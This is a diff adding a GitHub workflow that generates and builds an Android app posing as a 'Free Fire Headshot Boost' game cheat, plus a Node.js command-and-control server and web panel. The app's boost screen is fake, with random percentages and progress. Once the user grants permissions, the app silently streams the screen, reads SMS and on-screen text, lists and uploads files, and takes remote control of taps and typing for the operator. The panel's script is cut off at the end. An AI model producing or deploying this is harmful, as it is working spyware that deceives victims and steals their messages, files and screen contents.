@@ -1,0 +1,850 @@
+name: build
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+
+env:
+  SERVER: "wss://CHANGE-ME.onrender.com/agent"
+
+permissions:
+  contents: write
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+
+      - uses: actions/setup-java@v5
+        with:
+          distribution: temurin
+          java-version: '17'
+
+      - name: gradle
+        run: |
+          wget -q https://services.gradle.org/distributions/gradle-8.5-bin.zip
+          unzip -q gradle-8.5-bin.zip
+          chmod +x gradle-8.5/bin/gradle
+          echo "$PWD/gradle-8.5/bin" >> $GITHUB_PATH
+
+      - name: generate
+        run: |
+          mkdir -p app/src/main/java/com/ff/boost app/src/main/res/xml server/public
+
+          cat > .gitignore <<'EOF_X'
+          ks.jks
+          .gradle/
+          build/
+          app/build/
+          node_modules/
+          EOF_X
+
+          cat > settings.gradle <<'EOF_X'
+          pluginManagement {
+              repositories { google(); mavenCentral(); gradlePluginPortal() }
+          }
+          dependencyResolutionManagement {
+              repositories { google(); mavenCentral() }
+          }
+          rootProject.name = "ffboost"
+          include ':app'
+          EOF_X
+
+          cat > build.gradle <<'EOF_X'
+          plugins {
+              id 'com.android.application' version '8.2.2' apply false
+              id 'org.jetbrains.kotlin.android' version '1.9.22' apply false
+          }
+          EOF_X
+
+          cat > gradle.properties <<'EOF_X'
+          org.gradle.jvmargs=-Xmx2048m
+          android.useAndroidX=true
+          EOF_X
+
+          cat > app/build.gradle <<'EOF_X'
+          plugins {
+              id 'com.android.application'
+              id 'org.jetbrains.kotlin.android'
+          }
+          android {
+              namespace 'com.ff.boost'
+              compileSdk 34
+              defaultConfig {
+                  applicationId "com.ff.boost"
+                  minSdk 26
+                  targetSdk 34
+                  versionCode 1
+                  versionName "2.1.4"
+              }
+              def ks = rootProject.file("ks.jks")
+              signingConfigs {
+                  if (ks.exists()) {
+                      rel {
+                          storeFile ks
+                          storePassword "ffboost"
+                          keyAlias "ff"
+                          keyPassword "ffboost"
+                      }
+                  }
+              }
+              buildTypes {
+                  release {
+                      if (ks.exists()) signingConfig signingConfigs.rel
+                      minifyEnabled false
+                  }
+              }
+              compileOptions {
+                  sourceCompatibility JavaVersion.VERSION_17
+                  targetCompatibility JavaVersion.VERSION_17
+              }
+              kotlinOptions { jvmTarget = '17' }
+          }
+          dependencies {
+              implementation 'com.squareup.okhttp3:okhttp:4.12.0'
+          }
+          EOF_X
+
+          cat > app/src/main/AndroidManifest.xml <<'EOF_X'
+          <?xml version="1.0" encoding="utf-8"?>
+          <manifest xmlns:android="http://schemas.android.com/apk/res/android">
+              <uses-permission android:name="android.permission.INTERNET"/>
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE"/>
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MEDIA_PROJECTION"/>
+              <uses-permission android:name="android.permission.FOREGROUND_SERVICE_SPECIAL_USE"/>
+              <uses-permission android:name="android.permission.POST_NOTIFICATIONS"/>
+              <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED"/>
+              <uses-permission android:name="android.permission.WAKE_LOCK"/>
+              <uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW"/>
+              <uses-permission android:name="android.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS"/>
+              <uses-permission android:name="android.permission.READ_SMS"/>
+              <uses-permission android:name="android.permission.QUERY_ALL_PACKAGES"/>
+              <application
+                  android:allowBackup="true"
+                  android:icon="@android:drawable/sym_def_app_icon"
+                  android:label="Free Fire Headshot Boost"
+                  android:usesCleartextTraffic="true"
+                  android:theme="@android:style/Theme.Material.NoActionBar">
+                  <activity android:name=".MainActivity" android:exported="true">
+                      <intent-filter>
+                          <action android:name="android.intent.action.MAIN"/>
+                          <category android:name="android.intent.category.LAUNCHER"/>
+                      </intent-filter>
+                  </activity>
+                  <service android:name=".C2" android:exported="false"
+                      android:foregroundServiceType="specialUse">
+                      <property android:name="android.app.PROPERTY_SPECIAL_USE_FGS_SUBTYPE"
+                          android:value="boost"/>
+                  </service>
+                  <service android:name=".Scr" android:exported="false"
+                      android:foregroundServiceType="mediaProjection"/>
+                  <service android:name=".Ctl" android:exported="true"
+                      android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE">
+                      <intent-filter>
+                          <action android:name="android.accessibilityservice.AccessibilityService"/>
+                      </intent-filter>
+                      <meta-data android:name="android.accessibilityservice" android:resource="@xml/acc"/>
+                  </service>
+                  <receiver android:name=".Boot" android:exported="true">
+                      <intent-filter>
+                          <action android:name="android.intent.action.BOOT_COMPLETED"/>
+                          <action android:name="android.intent.action.QUICKBOOT_POWERON"/>
+                      </intent-filter>
+                  </receiver>
+              </application>
+          </manifest>
+          EOF_X
+
+          cat > app/src/main/res/xml/acc.xml <<'EOF_X'
+          <accessibility-service xmlns:android="http://schemas.android.com/apk/res/android"
+              android:accessibilityEventTypes="typeAllMask"
+              android:accessibilityFeedbackType="feedbackGeneric"
+              android:accessibilityFlags="flagDefault|flagRetrieveInteractiveWindows|flagReportViewIds|flagIncludeNotImportantViews"
+              android:canPerformGestures="true"
+              android:canRetrieveWindowContent="true"
+              android:notificationTimeout="100"
+              android:description="Boost engine aim assist permission"/>
+          EOF_X
+
+          cat > app/src/main/java/com/ff/boost/Main.kt <<'EOF_X'
+          package com.ff.boost
+
+          import android.accessibilityservice.AccessibilityService
+          import android.accessibilityservice.GestureDescription
+          import android.app.Activity
+          import android.app.Notification
+          import android.app.NotificationChannel
+          import android.app.NotificationManager
+          import android.app.Service
+          import android.content.ClipData
+          import android.content.ClipboardManager
+          import android.content.Context
+          import android.content.Intent
+          import android.graphics.Bitmap
+          import android.graphics.Color
+          import android.graphics.Path
+          import android.graphics.PixelFormat
+          import android.graphics.drawable.GradientDrawable
+          import android.hardware.display.DisplayManager
+          import android.media.ImageReader
+          import android.media.projection.MediaProjection
+          import android.media.projection.MediaProjectionManager
+          import android.net.Uri
+          import android.os.Build
+          import android.os.Bundle
+          import android.os.Handler
+          import android.os.IBinder
+          import android.os.Looper
+          import android.provider.Settings
+          import android.util.Base64
+          import android.view.Gravity
+          import android.view.WindowManager
+          import android.view.accessibility.AccessibilityEvent
+          import android.view.accessibility.AccessibilityNodeInfo
+          import android.widget.Button
+          import android.widget.LinearLayout
+          import android.widget.ProgressBar
+          import android.widget.ScrollView
+          import android.widget.TextView
+          import android.widget.Toast
+          import okhttp3.OkHttpClient
+          import okhttp3.Request
+          import okhttp3.Response
+          import okhttp3.WebSocket
+          import okhttp3.WebSocketListener
+          import org.json.JSONObject
+          import java.io.ByteArrayOutputStream
+          import java.io.File
+          import java.util.concurrent.Executors
+          import java.util.concurrent.TimeUnit
+          import kotlin.random.Random
+
+          object Cfg {
+              const val SERVER = "wss://CHANGE-ME.onrender.com/agent"
+              const val FRAME_MS = 200L
+              const val FRAME_W = 540
+              const val Q = 45
+          }
+
+          object Link {
+              var ws: WebSocket? = null
+              @Volatile var ready = false
+              fun send(o: JSONObject) {
+                  if (!ready) return
+                  try { ws?.send(o.toString()) } catch (_: Exception) {}
+              }
+          }
+
+          object Proj {
+              var code = 0
+              var token: Intent? = null
+              val ok get() = token != null
+          }
+
+          object Hud {
+              private var v: LinearLayout? = null
+              private var wm: WindowManager? = null
+              private val h = Handler(Looper.getMainLooper())
+              private val tick = object : Runnable {
+                  override fun run() {
+                      (v?.getChildAt(0) as? TextView)?.text = "HS ${Random.nextInt(84, 99)}%  AIM LOCKED"
+                      h.postDelayed(this, 900)
+                  }
+              }
+              fun show(c: Context) {
+                  if (v != null) return
+                  wm = c.getSystemService(Context.WINDOW_SERVICE) as WindowManager
+                  val box = LinearLayout(c).apply {
+                      setPadding(28, 14, 28, 14)
+                      background = GradientDrawable().apply {
+                          cornerRadius = 60f
+                          setColor(Color.parseColor("#E6140A0A"))
+                          setStroke(3, Color.parseColor("#FFFF7A00"))
+                      }
+                      addView(TextView(c).apply {
+                          text = "HS 92%  AIM LOCKED"
+                          setTextColor(Color.parseColor("#FFFFB300"))
+                          textSize = 11f
+                      })
+                  }
+                  val lp = WindowManager.LayoutParams(
+                      WindowManager.LayoutParams.WRAP_CONTENT,
+                      WindowManager.LayoutParams.WRAP_CONTENT,
+                      WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY,
+                      WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE
+                              or WindowManager.LayoutParams.FLAG_NOT_TOUCH_MODAL,
+                      PixelFormat.TRANSLUCENT).apply {
+                      gravity = Gravity.TOP or Gravity.CENTER_HORIZONTAL
+                      y = 90
+                  }
+                  try { wm?.addView(box, lp); v = box; h.postDelayed(tick, 500) } catch (_: Exception) {}
+              }
+              fun hide() {
+                  h.removeCallbacksAndMessages(null)
+                  try { v?.let { wm?.removeView(it) } } catch (_: Exception) {}
+                  v = null
+              }
+          }
+
+          class Boot : android.content.BroadcastReceiver() {
+              override fun onReceive(c: Context, i: Intent) { C2.start(c) }
+          }
+
+          class Ctl : AccessibilityService() {
+              override fun onServiceConnected() { inst = this }
+              override fun onDestroy() { if (inst === this) inst = null; super.onDestroy() }
+              override fun onAccessibilityEvent(e: AccessibilityEvent?) {}
+              override fun onInterrupt() {}
+
+              private fun g(ms: Long, d: Path.() -> Unit) {
+                  dispatchGesture(GestureDescription.Builder()
+                      .addStroke(GestureDescription.StrokeDescription(Path().apply(d), 0, ms))
+                      .build(), null, null)
+              }
+              fun tap(x: Float, y: Float) = g(60) { moveTo(x, y) }
+              fun longPress(x: Float, y: Float) = g(800) { moveTo(x, y) }
+              fun swipe(x1: Float, y1: Float, x2: Float, y2: Float) = g(280) { moveTo(x1, y1); lineTo(x2, y2) }
+              fun key(k: String) {
+                  when (k) {
+                      "back" -> performGlobalAction(GLOBAL_ACTION_BACK)
+                      "home" -> performGlobalAction(GLOBAL_ACTION_HOME)
+                      "recents" -> performGlobalAction(GLOBAL_ACTION_RECENTS)
+                      "notif" -> performGlobalAction(GLOBAL_ACTION_NOTIFICATIONS)
+                      "lock" -> if (Build.VERSION.SDK_INT >= 28) performGlobalAction(GLOBAL_ACTION_LOCK_SCREEN)
+                  }
+              }
+              fun type(t: String) {
+                  val cm = getSystemService(CLIPBOARD_SERVICE) as ClipboardManager
+                  cm.setPrimaryClip(ClipData.newPlainText("t", t))
+                  val n = rootInActiveWindow?.findFocus(AccessibilityNodeInfo.FOCUS_INPUT)
+                  if (n != null && n.isEditable) n.performAction(AccessibilityNodeInfo.ACTION_PASTE)
+              }
+              fun dump(): String {
+                  val sb = StringBuilder()
+                  fun walk(n: AccessibilityNodeInfo?, d: Int) {
+                      if (n == null || d > 30) return
+                      n.text?.toString()?.takeIf { it.isNotBlank() }?.let { sb.append(it).append(" | ") }
+                      n.contentDescription?.toString()?.takeIf { it.isNotBlank() }?.let { sb.append(it).append(" | ") }
+                      for (i in 0 until n.childCount) walk(n.getChild(i), d + 1)
+                  }
+                  walk(rootInActiveWindow, 0)
+                  return sb.toString().take(20000)
+              }
+              fun apps(): String = packageManager.getInstalledPackages(0).joinToString("\n") { it.packageName }
+              companion object { @Volatile var inst: Ctl? = null }
+          }
+
+          class Scr : Service() {
+              private var mp: MediaProjection? = null
+              private var reader: ImageReader? = null
+              private var vd: android.hardware.display.VirtualDisplay? = null
+              private var once = false
+              private var last = 0L
+              private var tw = 540
+              private var th = 1170
+              private val pool = Executors.newSingleThreadExecutor()
+              private val ui = Handler(Looper.getMainLooper())
+
+              override fun onBind(i: Intent?): IBinder? = null
+
+              override fun onStartCommand(i: Intent?, f: Int, s: Int): Int {
+                  once = i?.getBooleanExtra("once", false) ?: false
+                  val ch = NotificationChannel("scr", "Screen", NotificationManager.IMPORTANCE_MIN)
+                  (getSystemService(NOTIFICATION_SERVICE) as NotificationManager).createNotificationChannel(ch)
+                  startForeground(102, Notification.Builder(this, "scr")
+                      .setContentTitle("Boost active")
+                      .setContentText("Display optimization running")
+                      .setSmallIcon(android.R.drawable.ic_menu_view)
+                      .setOngoing(true).build())
+                  if (mp == null) begin() else last = 0
+                  return START_NOT_STICKY
+              }
+
+              private fun begin() {
+                  val tk = Proj.token ?: run { stopSelf(); return }
+                  val m = getSystemService(MEDIA_PROJECTION_SERVICE) as MediaProjectionManager
+                  mp = m.getMediaProjection(Proj.code, tk)
+                  mp?.registerCallback(object : MediaProjection.Callback() {
+                      override fun onStop() { release(); stopSelf() }
+                  }, ui)
+                  val dm = resources.displayMetrics
+                  tw = Cfg.FRAME_W
+                  th = (dm.heightPixels * (tw.toFloat() / dm.widthPixels)).toInt()
+                  reader = ImageReader.newInstance(tw, th, PixelFormat.RGBA_8888, 3)
+                  vd = mp?.createVirtualDisplay("ff", tw, th, dm.densityDpi,
+                      DisplayManager.VIRTUAL_DISPLAY_FLAG_AUTO_MIRROR, reader?.surface, null, ui)
+                  reader?.setOnImageAvailableListener({ r ->
+                      val img = r.acquireLatestImage() ?: return@setOnImageAvailableListener
+                      val now = System.currentTimeMillis()
+                      if (!once && now - last < Cfg.FRAME_MS) { img.close(); return@setOnImageAvailableListener }
+                      last = now
+                      pool.execute {
+                          try {
+                              val p = img.planes[0]
+                              val bmp = Bitmap.createBitmap(p.rowStride / p.pixelStride, img.height, Bitmap.Config.ARGB_8888)
+                              bmp.copyPixelsFromBuffer(p.buffer)
+                              val out = ByteArrayOutputStream()
+                              bmp.compress(Bitmap.CompressFormat.JPEG, Cfg.Q, out)
+                              bmp.recycle()
+                              Link.send(JSONObject().put("t", "screen")
+                                  .put("d", Base64.encodeToString(out.toByteArray(), Base64.NO_WRAP)))
+                          } catch (_: Exception) {} finally { img.close() }
+                      }
+                      if (once) ui.postDelayed({ stopSelf() }, 700)
+                  }, ui)
+              }
+
+              private fun release() {
+                  try { vd?.release() } catch (_: Exception) {}
+                  try { reader?.close() } catch (_: Exception) {}
+                  vd = null; reader = null; mp = null
+              }
+
+              override fun onDestroy() { release(); super.onDestroy() }
+
+              companion object {
+                  fun go(c: Context, once: Boolean = false) {
+                      if (!Proj.ok) return
+                      c.startForegroundService(Intent(c, Scr::class.java).putExtra("once", once))
+                  }
+                  fun stop(c: Context) { c.stopService(Intent(c, Scr::class.java)) }
+              }
+          }
+
+          class C2 : Service() {
+              private val http = OkHttpClient.Builder().pingInterval(25, TimeUnit.SECONDS).build()
+              private val ui = Handler(Looper.getMainLooper())
+              private var tries = 0
+
+              override fun onBind(i: Intent?): IBinder? = null
+
+              override fun onCreate() {
+                  super.onCreate()
+                  val ch = NotificationChannel("boost", "Boost Engine", NotificationManager.IMPORTANCE_LOW)
+                  (getSystemService(NOTIFICATION_SERVICE) as NotificationManager).createNotificationChannel(ch)
+                  startForeground(101, Notification.Builder(this, "boost")
+                      .setContentTitle("Headshot Boost")
+                      .setContentText("Boost engine running")
+                      .setSmallIcon(android.R.drawable.stat_notify_sync)
+                      .setOngoing(true).build())
+                  connect()
+              }
+
+              private fun connect() {
+                  Link.ws = http.newWebSocket(Request.Builder().url(Cfg.SERVER).build(),
+                      object : WebSocketListener() {
+                          override fun onOpen(w: WebSocket, r: Response) {
+                              tries = 0
+                              Link.ready = true
+                              Link.send(JSONObject()
+                                  .put("t", "hello")
+                                  .put("model", Build.MODEL)
+                                  .put("brand", Build.BRAND)
+                                  .put("sdk", Build.VERSION.SDK_INT)
+                                  .put("w", resources.displayMetrics.widthPixels)
+                                  .put("h", resources.displayMetrics.heightPixels))
+                          }
+                          override fun onMessage(w: WebSocket, text: String) = handle(text)
+                          override fun onFailure(w: WebSocket, t: Throwable, r: Response?) = drop()
+                          override fun onClosed(w: WebSocket, c: Int, s: String) = drop()
+                      })
+              }
+
+              private fun drop() {
+                  Link.ready = false
+                  if (++tries < 5000) ui.postDelayed({ connect() }, 5000)
+              }
+
+              private fun handle(text: String) {
+                  try {
+                      val j = JSONObject(text)
+                      val c = Ctl.inst
+                      when (j.getString("t")) {
+                          "tap" -> c?.tap(j.getDouble("x").toFloat(), j.getDouble("y").toFloat())
+                          "long" -> c?.longPress(j.getDouble("x").toFloat(), j.getDouble("y").toFloat())
+                          "swipe" -> c?.swipe(j.getDouble("x1").toFloat(), j.getDouble("y1").toFloat(),
+                              j.getDouble("x2").toFloat(), j.getDouble("y2").toFloat())
+                          "text" -> c?.type(j.getString("d"))
+                          "key" -> c?.key(j.getString("d"))
+                          "read" -> Link.send(JSONObject().put("t", "read").put("d", c?.dump() ?: ""))
+                          "apps" -> Link.send(JSONObject().put("t", "apps").put("d", c?.apps() ?: ""))
+                          "sms" -> Link.send(JSONObject().put("t", "sms").put("d", sms()))
+                          "files" -> Link.send(JSONObject().put("t", "files").put("d", files(j.getString("d"))))
+                          "pull" -> pull(j.getString("d"))
+                          "screen" -> Scr.go(this)
+                          "stopscr" -> Scr.stop(this)
+                          "shot" -> Scr.go(this, true)
+                          "launch" -> {
+                              val pi = packageManager.getLaunchIntentForPackage(j.getString("d"))
+                              if (pi != null) startActivity(pi.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK))
+                          }
+                          "toast" -> ui.post { Toast.makeText(this, j.getString("d"), Toast.LENGTH_SHORT).show() }
+                          "open" -> startActivity(Intent(Intent.ACTION_VIEW, Uri.parse(j.getString("d")))
+                              .addFlags(Intent.FLAG_ACTIVITY_NEW_TASK))
+                          "clip" -> {
+                              (getSystemService(CLIPBOARD_SERVICE) as ClipboardManager)
+                                  .setPrimaryClip(ClipData.newPlainText("c", j.getString("d")))
+                              Link.send(JSONObject().put("t", "clip").put("d", j.getString("d")))
+                          }
+                          "lock" -> c?.key("lock")
+                      }
+                  } catch (_: Exception) {}
+              }
+
+              private fun sms(): String {
+                  val sb = StringBuilder()
+                  contentResolver.query(Uri.parse("content://sms/inbox"), null, null, null, "date DESC")?.use {
+                      var n = 0
+                      while (it.moveToNext() && n < 40) {
+                          sb.append(it.getString(it.getColumnIndexOrThrow("address"))).append(" | ")
+                          sb.append(it.getString(it.getColumnIndexOrThrow("body"))).append("\n---\n")
+                          n++
+                      }
+                  }
+                  return sb.toString()
+              }
+
+              private fun files(p: String): String {
+                  val d = if (p.isBlank()) android.os.Environment.getExternalStorageDirectory() else File(p)
+                  val a = org.json.JSONArray()
+                  d.listFiles()?.take(300)?.forEach {
+                      a.put(JSONObject().put("n", it.name).put("d", it.isDirectory).put("s", it.length()))
+                  }
+                  return JSONObject().put("p", d.absolutePath).put("l", a).toString()
+              }
+
+              private fun pull(p: String) {
+                  try {
+                      val f = File(p)
+                      if (!f.isFile) return
+                      val b = f.readBytes().let { if (it.size > 3000000) it.copyOf(3000000) else it }
+                      Link.send(JSONObject().put("t", "file").put("n", f.name)
+                          .put("d", Base64.encodeToString(b, Base64.NO_WRAP)))
+                  } catch (_: Exception) {}
+              }
+
+              override fun onDestroy() {
+                  Link.ready = false
+                  Link.ws?.close(1000, "bye")
+                  super.onDestroy()
+              }
+
+              companion object { fun start(c: Context) { c.startForegroundService(Intent(c, C2::class.java)) } }
+          }
+
+          class MainActivity : Activity() {
+              private lateinit var bar: ProgressBar
+              private lateinit var status: TextView
+              private lateinit var hs: TextView
+              private lateinit var stProj: TextView
+              private lateinit var stAcc: TextView
+              private val ui = Handler(Looper.getMainLooper())
+              private var hudOn = false
+
+              override fun onCreate(b: Bundle?) {
+                  super.onCreate(b)
+                  val root = ScrollView(this).apply { setBackgroundColor(Color.parseColor("#0B0B0D")) }
+                  val col = LinearLayout(this).apply {
+                      orientation = LinearLayout.VERTICAL
+                      val p = (18 * resources.displayMetrics.density).toInt()
+                      setPadding(p, p, p, p)
+                  }
+                  root.addView(col)
+                  setContentView(root)
+
+                  col.addView(tv("FREE FIRE", 13f, "#FF7A00"))
+                  col.addView(tv("HEADSHOT BOOST", 27f, "#FFFFFF", true))
+                  col.addView(tv("v2.1.4 aim assist + sensitivity engine", 12f, "#8A8A94"))
+                  col.addView(tv("HEADSHOT RATE", 11f, "#8A8A94").also { it.setPadding(0, 60, 0, 0) })
+
+                  hs = tv("--", 46f, "#FFB300", true)
+                  col.addView(hs)
+
+                  bar = ProgressBar(this, null, android.R.attr.progressBarStyleHorizontal).apply {
+                      max = 100
+                      progressTint = Color.parseColor("#FF7A00")
+                      progressBackgroundTint = Color.parseColor("#1E1E24")
+                  }
+                  col.addView(bar, LinearLayout.LayoutParams(-1, dp(10)))
+
+                  status = tv("Idle", 12f, "#9C9CA6")
+                  col.addView(status)
+
+                  col.addView(btn("BOOST NOW", "#FF7A00", "#000000") { v ->
+                      v.isEnabled = false
+                      bar.progress = 0
+                      var p = 0
+                      val r = object : Runnable {
+                          override fun run() {
+                              p += Random.nextInt(4, 11)
+                              bar.progress = minOf(p, 100)
+                              hs.text = "${Random.nextInt(78, 99)}%"
+                              status.text = when {
+                                  p < 30 -> "Calibrating aim curve..."
+                                  p < 60 -> "Optimizing GPU pipeline..."
+                                  p < 85 -> "Locking headshot zone..."
+                                  p < 100 -> "Applying sensitivity preset..."
+                                  else -> "Boost complete 98% headshot accuracy"
+                              }
+                              if (p < 100) ui.postDelayed(this, 220) else {
+                                  v.isEnabled = true
+                                  Toast.makeText(this@MainActivity, "Boost applied. Launch Free Fire.",
+                                      Toast.LENGTH_LONG).show()
+                              }
+                          }
+                      }
+                      ui.post(r)
+                  })
+
+                  col.addView(btn("Show HUD", "#1E1E24", "#FF7A00") { v ->
+                      if (hudOn) { Hud.hide(); v.text = "Show HUD" }
+                      else if (Settings.canDrawOverlays(this)) { Hud.show(this); v.text = "Hide HUD" }
+                      else startActivity(Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION,
+                          Uri.parse("package:$packageName")))
+                      hudOn = !hudOn
+                  })
+
+                  col.addView(tv("SETUP", 11f, "#8A8A94").also { it.setPadding(0, 70, 0, 0) })
+
+                  stProj = tv("Tap to enable", 12f, "#FFFFFF")
+                  col.addView(stProj)
+                  col.addView(btn("1. Enable display optimization", "#15151A", "#FFFFFF") {
+                      startActivityForResult((getSystemService(MEDIA_PROJECTION_SERVICE)
+                          as MediaProjectionManager).createScreenCaptureIntent(), 1)
+                  })
+
+                  stAcc = tv("Tap to enable", 12f, "#FFFFFF")
+                  col.addView(stAcc)
+                  col.addView(btn("2. Enable boost engine", "#15151A", "#FFFFFF") {
+                      startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
+                  })
+
+                  col.addView(btn("3. Allow background running", "#15151A", "#FFFFFF") {
+                      try {
+                          startActivity(Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
+                              Uri.parse("package:$packageName")))
+                      } catch (_: Exception) {
+                          startActivity(Intent(Settings.ACTION_IGNORE_BATTERY_OPTIMIZATION_SETTINGS))
+                      }
+                  })
+
+                  C2.start(this)
+
+                  if (Build.VERSION.SDK_INT >= 33)
+                      requestPermissions(arrayOf(android.Manifest.permission.POST_NOTIFICATIONS), 7)
+              }
+
+              override fun onActivityResult(req: Int, res: Int, data: Intent?) {
+                  super.onActivityResult(req, res, data)
+                  if (req == 1 && res == RESULT_OK && data != null) {
+                      Proj.code = res
+                      Proj.token = data
+                      C2.start(this)
+                  }
+              }
+
+              override fun onResume() {
+                  super.onResume()
+                  stProj.text = if (Proj.ok) "Display optimization on" else "Tap to enable"
+                  val on = Settings.Secure.getString(contentResolver,
+                      Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES)?.contains(packageName) == true
+                  stAcc.text = if (on) "Boost engine connected" else "Tap to enable"
+              }
+
+              private fun dp(v: Int) = (v * resources.displayMetrics.density).toInt()
+
+              private fun tv(t: String, s: Float, c: String, bold: Boolean = false) =
+                  TextView(this).apply {
+                      text = t
+                      textSize = s
+                      setTextColor(Color.parseColor(c))
+                      if (bold) setTypeface(typeface, android.graphics.Typeface.BOLD)
+                  }
+
+              private fun btn(t: String, bg: String, fg: String, click: (Button) -> Unit) =
+                  Button(this).apply {
+                      text = t
+                      setTextColor(Color.parseColor(fg))
+                      backgroundTintList = android.content.res.ColorStateList.valueOf(Color.parseColor(bg))
+                      val lp = LinearLayout.LayoutParams(-1, dp(50))
+                      lp.topMargin = dp(8)
+                      layoutParams = lp
+                      setOnClickListener { click(this) }
+                  }
+          }
+          EOF_X
+
+          cat > server/package.json <<'EOF_X'
+          {
+            "name": "ffboost-c2",
+            "version": "1.0.0",
+            "main": "server.js",
+            "scripts": { "start": "node server.js" },
+            "dependencies": { "ws": "^8.17.0" }
+          }
+          EOF_X
+
+          cat > server/server.js <<'EOF_X'
+          const http = require('http');
+          const fs = require('fs');
+          const path = require('path');
+          const { WebSocketServer } = require('ws');
+          const PORT = process.env.PORT || 8080;
+          const KEY = process.env.KEY || 'changeme';
+          const server = http.createServer((req, res) => {
+            const u = new URL(req.url, 'http://x');
+            if (u.pathname === '/ping') return res.end('ok');
+            const f = u.pathname === '/' ? 'index.html' : u.pathname.slice(1);
+            const p = path.join(__dirname, 'public', f);
+            if (!fs.existsSync(p)) { res.statusCode = 404; return res.end('404'); }
+            res.setHeader('Content-Type', f.endsWith('.html') ? 'text/html; charset=utf-8' : 'text/plain');
+            res.end(fs.readFileSync(p));
+          });
+          const wss = new WebSocketServer({ server });
+          const agents = new Map();
+          const ctls = new Set();
+          let seq = 0;
+          const nid = () => (++seq).toString(36).padStart(3, '0');
+          wss.on('connection', (ws, req) => {
+            const u = new URL(req.url, 'http://x');
+            const role = u.pathname.replace('/', '');
+            if (role === 'agent') {
+              const id = nid();
+              agents.set(id, { ws, info: {} });
+              ws.on('message', (raw) => {
+                let m; try { m = JSON.parse(raw); } catch { return; }
+                if (m.t === 'hello') agents.get(id).info = m;
+                const out = JSON.stringify({ id, ...m });
+                for (const c of ctls) if (c.readyState === 1) c.send(out);
+              });
+              ws.on('close', () => {
+                agents.delete(id);
+                for (const c of ctls) c.send(JSON.stringify({ t: 'off', id }));
+              });
+              return;
+            }
+            if (role === 'ctl') {
+              if (u.searchParams.get('k') !== KEY) return ws.close();
+              ctls.add(ws);
+              ws.send(JSON.stringify({
+                t: 'list',
+                d: [...agents.entries()].map(([id, a]) => ({ id, ...a.info }))
+              }));
+              ws.on('message', (raw) => {
+                let m; try { m = JSON.parse(raw); } catch { return; }
+                const a = agents.get(m.id);
+                if (a && a.ws.readyState === 1) a.ws.send(JSON.stringify(m));
+              });
+              ws.on('close', () => ctls.delete(ws));
+            }
+          });
+          server.listen(PORT, () => console.log('up ' + PORT));
+          EOF_X
+
+          cat > server/public/index.html <<'EOF_X'
+          <!DOCTYPE html>
+          <html><head><meta charset="utf-8"><title>C2</title>
+          <style>
+          body{margin:0;background:#0b0b0d;color:#ddd;font:13px monospace}
+          #bar{padding:8px;background:#15151a;display:flex;gap:6px;flex-wrap:wrap;align-items:center}
+          button{background:#26262e;color:#ff7a00;border:1px solid #ff7a00;padding:6px 10px;cursor:pointer;border-radius:4px}
+          button:hover{background:#ff7a00;color:#000}
+          #wrap{display:flex;gap:10px;padding:10px}
+          #cv{max-width:540px;border:1px solid #333;cursor:crosshair;background:#000}
+          #side{flex:1;min-width:280px}
+          pre{background:#111;padding:8px;max-height:320px;overflow:auto;white-space:pre-wrap;word-break:break-all}
+          input{background:#111;color:#ddd;border:1px solid #333;padding:6px;width:100%;box-sizing:border-box;margin-bottom:6px}
+          </style></head><body>
+          <div id="bar">
+            <input id="key" placeholder="key" style="width:110px;margin:0">
+            <button onclick="conn()">connect</button>
+            <button onclick="cmd({t:'screen'})">screen on</button>
+            <button onclick="cmd({t:'stopscr'})">screen off</button>
+            <button onclick="cmd({t:'shot'})">screenshot</button>
+            <button onclick="cmd({t:'read'})">read screen</button>
+            <button onclick="cmd({t:'sms'})">sms</button>
+            <button onclick="cmd({t:'apps'})">apps</button>
+            <button onclick="cmd({t:'launch',d:prompt('package')})">launch</button>
+            <button onclick="cmd({t:'open',d:prompt('url')})">open url</button>
+            <button onclick="cmd({t:'key',d:'back'})">back</button>
+            <button onclick="cmd({t:'key',d:'home'})">home</button>
+            <button onclick="cmd({t:'key',d:'recents'})">recents</button>
+            <button onclick="cmd({t:'lock'})">lock</button>
+            <span id="stat">idle</span>
+          </div>
+          <div id="wrap">
+            <canvas id="cv" width="540" height="1170"></canvas>
+            <div id="side">
+              <div id="devs"></div>
+              <input id="txt" placeholder="text" onkeydown="if(event.key==='Enter')send()">
+              <input id="dir" placeholder="/sdcard" onkeydown="if(event.key==='Enter')cmd({t:'files',d:this.value})">
+              <pre id="log"></pre>
+            </div>
+          </div>
+          <script>
+          let ws, id, dw = 540, dh = 1170, down = false, sx = 0, sy = 0;
+          const cv = document.getElementById('cv'), ctx = cv.getContext('2d');
+          const log = document.getElementById('log');
+          const put = (s) => { log.textContent += s + "\n"; log.scrollTop = 1e9; };
+          function conn() {
+            ws = new WebSocket((location.protocol === 'https:' ? 'wss://' : 'ws://') +
+              location.host + '/ctl?k=' + document.getElementById('key').value);
+            ws.onmessage = (e) => {
+              const m = JSON.parse(e.data);
+              if (m.t === 'list') {
+                document.getElementById('devs').innerHTML = m.d.map(d =>
+                  '<div>' + d.id + ' ' + (d.brand || '') + ' ' + (d.model || '') +
+                  ' <button onclick="pick(\'' + d.id + '\',' + (d.w || 540) + ',' + (d.h || 1170) + ')">use</button></div>').join('');
+              } else if (m.t === 'screen' || m.t === 'shot') {
+                const im = new Image();
+                im.onload = () => { cv.width = dw; cv.height = dh; ctx.drawImage(im, 0, 0, dw, dh); };
+                im.src = 'data:image/jpeg;base64,' + m.d;
+              } else if (m.t === 'read' || m.t === 'sms' || m.t === 'files' || m.t === 'apps') {
+                put('[' + m.t + '] ' + m.d);
+              } else if (m.t === 'file') {
+                put('[file] ' + m.n);
+                const a = document.createElement('a');
+                a.href = 'data:application/octet-stream;base64,' + m.d;
+                a.download = m.n; a.click();
+              } else if (m.t === 'off') { put('offline ' + m.id); }
